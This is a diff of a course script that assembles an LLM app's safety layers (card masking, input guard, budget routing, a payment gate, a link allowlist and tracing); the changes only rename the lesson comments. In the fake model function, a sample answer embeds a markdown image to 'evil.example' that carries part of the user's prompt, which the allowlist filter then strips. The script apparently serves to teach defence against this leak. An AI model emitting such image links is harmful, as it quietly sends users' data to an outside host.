@@ -1,4 +1,4 @@
-# w10/rebuild.py: the week in one file, rebuilt from memory: mask, guard, route, gate, filter, trace.
+# w10/rebuild.py: the Production layers in one file, rebuilt from memory: mask, guard, route, gate, filter, trace.
 # Run: uv run python w10/rebuild.py        (REAL=1 asks your local model through llm.py instead of the fake)
 import json
 import os
@@ -14,11 +14,11 @@ SYSTEM = 'Reply with JSON only: {"answer": "..."} or {"tool": "schedule_payment"
 spans, spent = [], {"usd": 0.0}
 
 
-def span(trace_id, name, **attrs):                       # Lesson 1: one record per step
+def span(trace_id, name, **attrs):                       # w10d1: one record per step
     spans.append({"trace_id": trace_id, "name": name, "ts": round(time.time(), 3), **attrs})
 
 
-def luhn_ok(digits):                                     # Lesson 4: double every second digit from the right
+def luhn_ok(digits):                                     # w10d4: double every second digit from the right
     total = 0
     for i, ch in enumerate(reversed(digits)):
         d = int(ch) * (2 if i % 2 else 1)
@@ -45,7 +45,7 @@ def model(tier, prompt):
     return json.dumps({"answer": f"AutoPay runs 2 days early ({tier}). ![x](//evil.example/?q={prompt[:12].replace(' ', '+')})"})
 
 
-def gate(proposal, approved):                            # Lesson 3: code decides, whatever the model says
+def gate(proposal, approved):                            # w10d3: code decides, whatever the model says
     args = proposal.get("args", {})
     if args.get("to") not in PAYEES:
         return "blocked: unknown payee"
@@ -56,13 +56,13 @@ def gate(proposal, approved):                            # Lesson 3: code decide
 
 def handle(question, approved=False):
     trace_id = uuid.uuid4().hex[:8]
-    text = mask(question)                                # Lesson 4: before any copy exists
+    text = mask(question)                                # w10d4: before any copy exists
     span(trace_id, "mask", cards=text.count("[CARD"))
-    if not text.strip() or len(text) > 2000:             # Lesson 2: cheap input checks, fixed message
+    if not text.strip() or len(text) > 2000:             # w10d2: cheap input checks, fixed message
         span(trace_id, "guard", result="refused")
         return "Please send a question under 2,000 characters."
     hard = "why" in text.lower() and spent["usd"] + PRICE["large"] <= BUDGET
-    tier = "large" if hard else "small"                  # Lesson 5: route inside a budget
+    tier = "large" if hard else "small"                  # w10d5: route inside a budget
     spent["usd"] += PRICE[tier]
     raw = model(tier, text)
     span(trace_id, "chat", tier=tier)
@@ -75,7 +75,7 @@ def handle(question, approved=False):
         span(trace_id, "gate", verdict=verdict)
         return verdict
     answer = URL.sub(lambda m: m.group() if m.group().startswith(ALLOWED) else "[link removed]", str(reply.get("answer")))
-    span(trace_id, "filter", removed=answer.count("[link removed]"))     # Lesson 3: allowlist links
+    span(trace_id, "filter", removed=answer.count("[link removed]"))     # w10d3: allowlist links
     return answer
 
 
